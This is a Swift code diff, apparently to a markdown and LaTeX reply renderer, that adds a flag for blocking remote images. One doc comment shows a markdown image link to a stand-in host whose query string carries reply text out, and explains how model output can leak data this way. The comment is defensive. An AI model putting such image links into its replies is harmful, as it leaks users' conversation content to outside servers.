@@ -7,8 +7,11 @@
 
 import SwiftUI
 
-/// A configuration structure for defining theme properties.
-public struct ThemeConfiguration: Equatable, Hashable {
+/// How a reply looks (colours, font, skin) and what its page may load.
+///
+/// A value type: keep one per screen (`static let` is fine) and derive
+/// per-message variants with `with(style:)`.
+public struct ThemeConfiguration: Equatable, Hashable, Sendable {
     /// The background color of the theme.
     public let backgroundColor: Color
 
@@ -30,7 +33,20 @@ public struct ThemeConfiguration: Equatable, Hashable {
     /// Defaults to `.standard`. See `RenderStyle`.
     public let style: RenderStyle
 
-    /// The `Font` generated from `fontFamily` and `fontSize`.
+    /// Whether reply images may load from `https:` URLs. Defaults to `true`.
+    ///
+    /// Rendered content is often untrusted (chat or model output), and a
+    /// remote image is a request to a server the content chose: it reveals
+    /// that the reply was shown, and a URL can carry text out of it
+    /// (`![](https://example.com/?q=…)`). Set `false` to allow only
+    /// `data:` images and your skin's own files; the page's CSP then
+    /// refuses every remote image and CSS `url()`.
+    public let allowsRemoteImages: Bool
+
+    /// A SwiftUI `Font` for `fontFamily` at `fontSize`, for native text
+    /// next to a reply. MDLatex serves `fontFamily` to its WebView itself;
+    /// for this `Font` to match, the family must also be registered with
+    /// the app (`UIAppFonts` or `CTFontManagerRegisterFontsForURL`).
     public var font: Font {
         Font.custom(fontFamily, size: fontSize)
     }
@@ -43,13 +59,15 @@ public struct ThemeConfiguration: Equatable, Hashable {
     ///   - fontFamily: The custom font family name. Defaults to "PlusJakartaSans-Medium" (bundled).
     ///   - userInteractionEnabled: A Boolean indicating whether user interaction is enabled. Defaults to `true`.
     ///   - style: How the reply is drawn. Defaults to `.standard`.
+    ///   - allowsRemoteImages: Whether reply images may load over `https:`. Defaults to `true`.
     public init(
         backgroundColor: Color = .black,
         fontColor: Color = .white,
         fontSize: CGFloat = 16,
         fontFamily: String = "PlusJakartaSans-Medium",
         userInteractionEnabled: Bool = true,
-        style: RenderStyle = .standard
+        style: RenderStyle = .standard,
+        allowsRemoteImages: Bool = true
     ) {
         self.backgroundColor = backgroundColor
         self.fontColor = fontColor
@@ -57,6 +75,7 @@ public struct ThemeConfiguration: Equatable, Hashable {
         self.fontFamily = fontFamily
         self.userInteractionEnabled = userInteractionEnabled
         self.style = style
+        self.allowsRemoteImages = allowsRemoteImages
     }
 
     /// Returns a copy with a different `style`, keeping every other field.
@@ -69,7 +88,8 @@ public struct ThemeConfiguration: Equatable, Hashable {
             fontSize: fontSize,
             fontFamily: fontFamily,
             userInteractionEnabled: userInteractionEnabled,
-            style: style
+            style: style,
+            allowsRemoteImages: allowsRemoteImages
         )
     }
 
@@ -78,6 +98,6 @@ public struct ThemeConfiguration: Equatable, Hashable {
     /// assembled template; when this changes the template is re-assembled
     /// instead of serving the first theme the cell was ever rendered with.
     var templateSignature: String {
-        "\(style.signature)|\(fontFamily)|\(fontSize)|\(fontColor.toHexString())|\(backgroundColor.toHexString())"
+        "\(style.signature)|\(fontFamily)|\(fontSize)|\(fontColor.toHexString())|\(backgroundColor.toHexString())|\(allowsRemoteImages)"
     }
 }
